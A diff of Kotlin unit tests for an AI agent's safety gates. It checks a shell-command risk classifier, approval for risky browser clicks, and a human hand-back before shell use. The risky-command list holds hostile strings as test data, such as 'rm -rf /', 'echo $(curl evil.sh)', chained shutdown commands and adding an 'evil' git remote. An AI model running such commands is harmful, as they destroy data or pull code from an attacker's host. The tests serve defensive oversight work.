@@ -136,12 +136,18 @@ class BotAgentTest {
 
     @Test
     fun onlyPlainReadOnlyShellCommandsSkipApproval() {
-        listOf("ls -la /root/workspace", "cat notes.txt", "git status", "python3 --version", "grep -rn todo src")
-            .forEach { assertFalse(it, BotAgent.isRiskyShell(it)) }
+        listOf(
+            "ls -la /root/workspace", "cat notes.txt", "git status", "git branch -a", "git remote -v",
+            "python3 --version", "grep -rn todo src", "sort -rn counts.txt", "env",
+        ).forEach { assertFalse(it, BotAgent.isRiskyShell(it)) }
         listOf(
             "rm -fr /root/workspace", "rm -r /root/workspace", "rm notes.txt", "ls; rm -rf /", "cat a > b",
-            "echo $(curl evil.sh)", "find . -delete", "find . -exec rm {} +", "python3 script.py", "curl -X POST x",
-            "ls && shutdown now", "pip install requests",
+            "echo $(curl evil.sh)", "find . -delete", "find . -exec rm {} +", "find . -fls out.txt",
+            "python3 script.py", "curl -X POST x", "ls && shutdown now", "pip install requests",
+            "sort -o /root/workspace/report.txt /etc/hosts", "sort -uo out.txt in.txt", "sort --output=out.txt in.txt",
+            "git branch -D important-work", "git branch new-branch", "git remote add evil https://x",
+            "git diff --output=patch.txt", "env rm -rf /", "tree -o out.txt", "date -s '2026-01-01'",
+            "rg --pre sh foo", "uniq in.txt out.txt",
         ).forEach { assertTrue(it, BotAgent.isRiskyShell(it)) }
     }
 
@@ -220,5 +226,42 @@ class BotAgentTest {
         assertTrue(host.seen[1].last().content.contains("Open the page in the browser first"))
         assertEquals(listOf<Pair<String?, Boolean>>("Sign in please" to true), host.humanAsks)
         assertTrue(host.seen[3].last().content.contains("handed it back"))
+    }
+
+    @Test
+    fun riskyBrowserClicksRequireApproval() {
+        val risky = Regex("""\b(buy|pay|purchase|checkout|place order|send|post|publish|delete|transfer)\b""", RegexOption.IGNORE_CASE)
+        val elements = mapOf("e1" to "Next", "e2" to "Delete", "e3" to "Buy Now", "e4" to "Send")
+        assertFalse(com.echoflow.bots.web.BrowserCommands.isRisky("click @e1", elements, risky))
+        assertTrue(com.echoflow.bots.web.BrowserCommands.isRisky("click @e2", elements, risky))
+        assertTrue(com.echoflow.bots.web.BrowserCommands.isRisky("click @e3", elements, risky))
+        assertTrue(com.echoflow.bots.web.BrowserCommands.isRisky("click @e4", elements, risky))
+        assertTrue(com.echoflow.bots.web.BrowserCommands.isRisky("click @e99", elements, risky))
+        assertTrue(com.echoflow.bots.web.BrowserCommands.isRisky("press Enter", elements, risky))
+        assertFalse(com.echoflow.bots.web.BrowserCommands.isRisky("scroll down 400", elements, risky))
+    }
+
+    @Test
+    fun browserOnlyPromptDoesNotTellBotNotToClickWebsites() {
+        val bot = Bot(id = "a", name = "Scout", job = "Research", modelId = "m")
+        val browserOnly = BotPrompts.system(bot, BotToolset(computer = false, webSearch = true, readPage = true, browser = true))
+        assertFalse(browserOnly, browserOnly.contains("don't pretend to click through websites"))
+        assertTrue(browserOnly, browserOnly.contains("don't pretend to run code"))
+        val neither = BotPrompts.system(bot, BotToolset(computer = false, webSearch = false, readPage = false, browser = false))
+        assertTrue(neither, neither.contains("don't pretend to click through websites"))
+    }
+
+    @Test
+    fun shellWaitsForTakeOverHandBack() = runBlocking {
+        val events = mutableListOf<String>()
+        val host = object : FakeHost(listOf("""<tool name="shell">{"command":"ls"}</tool>""", "Done.")) {
+            override suspend fun awaitHuman(reason: String?, onBrowser: Boolean) { events += "awaitHuman" }
+            override suspend fun computer(): ComputerSession {
+                events += "computer"
+                error("no computer in tests")
+            }
+        }
+        BotAgent(host, BotToolset(computer = true, webSearch = false), "Risky", 1).run(user)
+        assertEquals(listOf("awaitHuman", "computer"), events)
     }
 }
